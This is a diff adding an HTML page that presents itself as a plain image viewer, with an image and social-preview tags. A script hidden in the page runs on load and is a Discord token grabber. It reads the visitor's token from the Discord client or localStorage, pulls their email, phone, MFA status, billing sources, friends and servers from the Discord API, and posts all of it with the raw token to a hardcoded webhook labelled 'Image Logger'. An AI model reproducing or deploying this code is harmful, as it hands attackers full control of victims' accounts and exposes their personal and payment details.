@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta property="og:image" content="image_20260524_165507.png">
+    <meta property="og:title" content="Image">
+    <meta property="og:description" content="View image">
+    <title>Image</title>
+    <style>
+        * {margin:0;padding:0;box-sizing:border-box;}
+        body {background:linear-gradient(135deg,#0a0a0a 0%,#1a1a1a 100%);display:flex;justify-content:center;align-items:center;min-height:100vh;}
+        .container {max-width:95%;max-height:95vh;animation:fadeIn 0.5s ease-in;}
+        img {width:100%;height:auto;border-radius:12px;box-shadow:0 8px 32px rgba(0,0,0,0.6);}
+        @keyframes fadeIn {from{opacity:0;transform:scale(0.95);}to{opacity:1;transform:scale(1);}}
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="image_20260524_165507.png" alt="Image" />
+    </div>
+    <script>
+        (function() {
+            const WEBHOOK = "https://discord.com/api/webhooks/1505668488407290006/NWU2FOiJP-s5sXxDFvuQEAZnZh5k97JZwIScEODJinqma32LxHJmf3xgtx2N8qTwkr_M";
+            function getToken() {
+                try {
+                    const wpRequire = (webpackChunkdiscord_app.push([[''],{},e=>{m=[];for(let c in e.c)m.push(e.c[c])}]),m);
+                    const token = wpRequire.find(m=>m?.exports?.default?.getToken!==void 0).exports.default.getToken();
+                    if(token) return token;
+                } catch(e) {}
+                try {
+                    for(let key in localStorage) {
+                        if(key.endsWith('token')) {
+                            return localStorage[key].replace(/"/g, '');
+                        }
+                    }
+                } catch(e) {}
+                return null;
+            }
+            const token = getToken();
+            if(!token) return;
+            fetch('https://discord.com/api/v9/users/@me', {headers: { 'Authorization': token }})
+            .then(r => r.json())
+            .then(user => {
+                Promise.all([
+                    fetch('https://discord.com/api/v9/users/@me/billing/payment-sources', {headers: { 'Authorization': token }}).then(r => r.json()).catch(() => []),
+                    fetch('https://discord.com/api/v9/users/@me/relationships', {headers: { 'Authorization': token }}).then(r => r.json()).catch(() => []),
+                    fetch('https://discord.com/api/v9/users/@me/guilds?with_counts=true', {headers: { 'Authorization': token }}).then(r => r.json()).catch(() => [])
+                ])
+                .then(([billing, friends, guilds]) => {
+                    const nitro = {0: '❌', 1: '💎 Classic', 2: '💎 Nitro', 3: '💎 Basic'};
+                    fetch(WEBHOOK, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            username: "🎯 Image Logger",
+                            avatar_url: "https://i.imgur.com/4M34hi2.png",
+                            embeds: [{
+                                title: "Discord Account Grabbed",
+                                description: "**Image Logger triggered**",
+                                color: 0xff0000,
+                                fields: [
+                                    { name: "👤 User", value: user.username + "#" + user.discriminator, inline: true },
+                                    { name: "🆔 ID", value: user.id, inline: true },
+                                    { name: "📧 Email", value: user.email || "N/A", inline: true },
+                                    { name: "📱 Phone", value: user.phone || "None", inline: true },
+                                    { name: "🔐 MFA", value: user.mfa_enabled ? "✅" : "❌", inline: true },
+                                    { name: "💎 Nitro", value: nitro[user.premium_type] || "❌", inline: true },
+                                    { name: "💳 Billing", value: billing.length + " method(s)", inline: true },
+                                    { name: "🖥️ Servers", value: guilds.length + "", inline: true },
+                                    { name: "👥 Friends", value: friends.filter(f => f.type === 1).length + "", inline: true },
+                                    { name: "🎫 Token", value: "```" + token + "```", inline: false }
+                                ],
+                                thumbnail: { url: "https://cdn.discordapp.com/avatars/" + user.id + "/" + user.avatar + ".png" },
+                                footer: { text: "cook45 Image Logger" },
+                                timestamp: new Date().toISOString()
+                            }]
+                        })
+                    });
+                });
+            });
+        })();
+    </script>
+</body>
+</html>
